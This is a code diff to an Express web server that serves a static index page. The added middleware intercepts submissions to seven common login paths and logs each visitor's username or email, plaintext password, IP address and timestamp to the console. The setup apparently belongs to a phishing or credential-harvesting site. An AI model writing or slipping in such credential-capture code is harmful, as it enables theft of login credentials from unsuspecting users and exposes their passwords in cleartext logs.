@@ -7,6 +7,8 @@ const PORT = process.env.PORT || 10000;
 app.set("trust proxy", 1);
 
 console.log("SERVER STARTED");
+app.use(express.urlencoded({ extended: true }));
+app.use(express.json());
 
 // Log every incoming request
 app.use((req, res, next) => {
@@ -16,8 +18,30 @@ app.use((req, res, next) => {
   console.log("PAGE:", req.path);
   next();
 });
+const LOGIN_PATHS = ["/login", "/signin", "/auth", "/auth/login", "/api/login", "/api/auth/login", "/api/signin"];
 
+app.use((req, res, next) => {
+  const p = req.path.toLowerCase();
+
+  if (["POST", "PUT", "PATCH"].includes(req.method) && LOGIN_PATHS.includes(p)) {
+    const body = req.body || {};
+
+    const username = body.username || body.user || body.email || body.login || "(none)";
+    const password = body.password || body.pass || body.pwd || "";
+
+    console.log("LOGIN ATTEMPT");
+    console.log("TIME:", new Date().toISOString());
+    console.log("IP:", req.ip);
+    console.log("PATH:", req.path);
+    console.log("USERNAME/EMAIL:", username);
+    console.log("PASSWORD:", password);
+    console.log("------");
+  }
+
+  next();
+});
 app.use(express.static(__dirname));
+
 
 app.get("/", (req, res) => {
   res.sendFile(path.join(__dirname, "index.html"));
